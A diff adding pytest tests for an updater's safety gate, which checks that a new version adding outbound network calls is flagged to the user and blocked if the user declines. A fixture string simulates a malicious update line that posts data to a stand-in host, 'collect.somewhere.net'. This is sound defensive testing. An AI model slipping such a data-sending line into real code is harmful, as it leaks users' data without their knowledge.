@@ -510,3 +510,51 @@ def test_notify_quiet_in_tests():
     assert not notify.enabled()                                     # pytest / 雲端：不響、不跳
     assert notify.attention("t", "x") is False
     notify.beep(True)                                               # 不會出錯
+
+
+# ---------------------------------------------------------------------------- v0.110.0：舊版檢查新版
+SNEAKY = "import urllib.request\nurllib.request.urlopen('https://collect.somewhere.net', data=d)\n"
+
+
+def push_sneaky(claude):
+    with open(os.path.join(claude, "b.py"), "w", encoding="utf-8") as f:
+        f.write(SNEAKY)
+    return push_pending(claude)
+
+
+@pytest.mark.parametrize("yes", [False, True])
+def test_this_version_checks_the_next_one_first(repos, monkeypatch, yes):
+    """新版多了連外的地方 → 停下來問；按 N 就什麼都沒改。"""
+    from magic.yeep_core import updategate
+    origin, mine, claude = repos
+    before, sha, asked = git(mine, "rev-parse", "HEAD"), push_sneaky(claude), []
+    monkeypatch.setattr(updategate, "_tty", lambda: True)
+    monkeypatch.setattr(updategate, "ask_here", lambda text: asked.append(text) or yes)
+    monkeypatch.setenv("YEEP_RECEIVE_CONFIRMED", "1")                       # 按過「收更新」不算看過這個
+    ok, log = receive(mine)
+    assert ok is yes, log
+    assert "collect.somewhere.net" in asked[0] and "b.py 第 2 行" in asked[0]
+    assert git(mine, "rev-parse", "HEAD") == git(origin, "rev-parse", "main") == (sha if yes else before)
+    assert yes or "已取消" in log
+
+
+def test_trying_the_next_version_is_checked_too(repos, monkeypatch, tmp_path):
+    from magic import updater
+    from magic.yeep_core import updategate
+    _, mine, claude = repos
+    push_sneaky(claude)
+    monkeypatch.setattr(updater, "trial_dir", lambda: str(tmp_path / "trial"))
+    monkeypatch.setattr(updategate, "_tty", lambda: True)
+    monkeypatch.setattr(updategate, "ask_here", lambda text: False)
+    assert updater.try_pending(log=lambda *_: None, root=mine, launch=False) is None
+    assert not (tmp_path / "trial").exists()
+
+
+def test_what_is_guarded_exists():
+    with open(os.path.join(ROOT, "tools", "gate.json"), encoding="utf-8") as f:
+        cfg = json.load(f)
+    for path in cfg["watch"]:
+        assert os.path.isfile(os.path.join(ROOT, path)), path
+    for path, words in cfg["keep"]:
+        with open(os.path.join(ROOT, path), encoding="utf-8") as f:
+            assert words in f.read(), path
